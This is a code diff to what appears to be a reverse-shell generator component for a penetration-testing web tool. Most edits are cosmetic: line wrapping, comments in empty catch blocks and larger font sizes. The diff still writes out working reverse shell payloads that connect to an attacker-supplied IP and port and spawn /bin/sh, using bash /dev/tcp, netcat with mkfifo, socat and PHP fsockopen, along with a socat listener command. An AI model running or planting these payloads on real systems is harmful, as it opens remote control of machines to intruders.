@@ -28,14 +28,16 @@ const SHELLS: ShellTemplate[] = [
     id: "bash-read",
     name: "Bash Readline",
     category: "Linux",
-    raw: (ip, port) => `exec 5<>/dev/tcp/${ip}/${port}; cat <&5 | while read line; do $line 2>&5 >&5; done`,
+    raw: (ip, port) =>
+      `exec 5<>/dev/tcp/${ip}/${port}; cat <&5 | while read line; do $line 2>&5 >&5; done`,
     notes: "Pure shell loop executing incoming lines. Does not require interactive bash.",
   },
   {
     id: "nc-mkfifo",
     name: "Netcat mkfifo",
     category: "Linux",
-    raw: (ip, port) => `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ${ip} ${port} >/tmp/f`,
+    raw: (ip, port) =>
+      `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ${ip} ${port} >/tmp/f`,
     notes: "Works on standard modern Netcat (openbsd) where -e is disabled.",
   },
   {
@@ -92,16 +94,15 @@ const SHELLS: ShellTemplate[] = [
     id: "socat",
     name: "Socat TTY",
     category: "Linux",
-    raw: (ip, port) =>
-      `socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:${ip}:${port}`,
-    notes: "Full PTY shell with job control. Catch with: socat file:`tty`,raw,echo=0 tcp-listen:${port}",
+    raw: (ip, port) => `socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:${ip}:${port}`,
+    notes:
+      "Full PTY shell with job control. Catch with: socat file:`tty`,raw,echo=0 tcp-listen:${port}",
   },
   {
     id: "php-exec",
     name: "PHP Exec",
     category: "Scripting",
-    raw: (ip, port) =>
-      `php -r '$sock=fsockopen("${ip}",${port});exec("/bin/sh -i <&3 >&3 2>&3");'`,
+    raw: (ip, port) => `php -r '$sock=fsockopen("${ip}",${port});exec("/bin/sh -i <&3 >&3 2>&3");'`,
     notes: "Requires allow_url_fopen or direct fsockopen execution permissions.",
   },
   {
@@ -162,21 +163,27 @@ export function RevShellGen() {
       const savedPort = localStorage.getItem("revshell_port");
       if (savedIp) setIp(savedIp);
       if (savedPort) setPort(savedPort);
-    } catch {}
+    } catch {
+      // Storage can be blocked. The tool works without it.
+    }
   }, []);
 
   const handleIpChange = (val: string) => {
     setIp(val);
     try {
       localStorage.setItem("revshell_ip", val);
-    } catch {}
+    } catch {
+      // Storage can be blocked. The tool works without it.
+    }
   };
 
   const handlePortChange = (val: string) => {
     setPort(val);
     try {
       localStorage.setItem("revshell_port", val);
-    } catch {}
+    } catch {
+      // Storage can be blocked. The tool works without it.
+    }
   };
 
   const selectedShell = useMemo(
@@ -257,7 +264,7 @@ export function RevShellGen() {
           <div className="space-y-1.5">
             <label className="text-xs font-mono uppercase text-muted-foreground tracking-wider flex items-center justify-between">
               <span>LHOST (IP)</span>
-              <span className="text-[10px] text-emerald-400">TUN0 / HOST</span>
+              <span className="text-[12px] text-emerald-400">TUN0 / HOST</span>
             </label>
             <input
               type="text"
@@ -271,7 +278,7 @@ export function RevShellGen() {
           <div className="space-y-1.5">
             <label className="text-xs font-mono uppercase text-muted-foreground tracking-wider flex items-center justify-between">
               <span>LPORT (Port)</span>
-              <span className="text-[10px] text-cyan-400">LISTENER</span>
+              <span className="text-[12px] text-cyan-400">LISTENER</span>
             </label>
             <input
               type="text"
@@ -343,7 +350,7 @@ export function RevShellGen() {
                   <div className="min-w-0">
                     <div className="flex items-center gap-2">
                       <span className="font-semibold text-sm text-foreground">{shell.name}</span>
-                      <span className="text-[10px] px-2 py-0.5 rounded-md border border-border bg-muted/60 font-mono">
+                      <span className="text-[12px] px-2 py-0.5 rounded-md border border-border bg-muted/60 font-mono">
                         {shell.category}
                       </span>
                     </div>
@@ -355,7 +362,7 @@ export function RevShellGen() {
                   </div>
                   <Terminal
                     className={`w-4 h-4 shrink-0 ${
-                      isSelected ? "text-emerald-400" : "text-muted-foreground/50"
+                      isSelected ? "text-emerald-400" : "text-muted-foreground"
                     }`}
                   />
                 </button>
@@ -414,7 +421,7 @@ export function RevShellGen() {
                 <Sparkles className="w-3.5 h-3.5 text-cyan-400" />
                 One-Click Catch Listeners
               </span>
-              <span className="text-[11px] font-mono text-muted-foreground">Port: {port}</span>
+              <span className="text-[12px] font-mono text-muted-foreground">Port: {port}</span>
             </div>
 
             <div className="space-y-2">
@@ -447,7 +454,7 @@ export function RevShellGen() {
                     className="flex items-center justify-between gap-3 p-2.5 rounded-lg border border-border bg-background/50 hover:border-cyan-500/30 transition-all font-mono text-xs"
                   >
                     <div className="min-w-0 flex-1">
-                      <div className="text-[10px] text-muted-foreground uppercase mb-0.5">
+                      <div className="text-[12px] text-muted-foreground uppercase mb-0.5">
                         {listener.label}
                       </div>
                       <div className="text-cyan-300 truncate">{listener.cmd}</div>
